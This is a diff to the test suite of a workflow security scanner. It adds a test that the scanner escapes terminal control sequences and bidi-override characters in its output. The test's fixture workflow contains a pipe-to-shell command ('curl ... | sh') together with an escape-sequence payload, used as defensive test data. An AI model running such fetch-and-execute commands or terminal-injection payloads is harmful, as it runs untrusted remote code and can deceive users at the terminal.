@@ -83,7 +83,7 @@ def test_sarif_structure(repo, tmp_path, capsys):
         assert location["artifactLocation"]["uriBaseId"] == "%SRCROOT%"
         assert location["region"]["startLine"] >= 1
         assert result["level"] in ("error", "warning", "note")
-        assert result["partialFingerprints"]["actaudit/v1"]
+        assert result["partialFingerprints"]["actaudit/v2"]
     assert "Found" in capsys.readouterr().err
 
 
@@ -125,3 +125,19 @@ def test_invalid_yaml_is_reported_not_fatal(repo):
     result = scan([repo.root], display_base=repo.root)
     assert any("broken.yml" in e and "invalid YAML" in e for e in result.errors)
     assert [f.rule_id for f in result.findings] == ["AA006", "AA001"]
+
+
+def test_text_output_escapes_terminal_control_sequences(repo, capsys):
+    """A hostile workflow must not be able to send escape sequences (or bidi overrides) to the terminal."""
+    # YAML forbids raw control characters, but a double-quoted scalar can spell them as escapes
+    esc, bel, rlo = chr(0x1B), chr(0x07), chr(0x202E)
+    backslash = chr(92)
+    repo.workflow(
+        "on: push\npermissions: {}\njobs:\n  a:\n    runs-on: ubuntu-latest\n    steps:\n"
+        f'      - run: "curl http://get.example.com | sh # {backslash}e]0;pwned{backslash}a {rlo}"\n'
+    )
+    cli.main([str(repo.root), "--no-color", "--fail-on", "none"])
+    out = capsys.readouterr().out
+    assert "AA015" in out
+    assert esc not in out and bel not in out and rlo not in out
+    assert f"{backslash}x1b]0;pwned{backslash}x07" in out and f"{backslash}u202e" in out
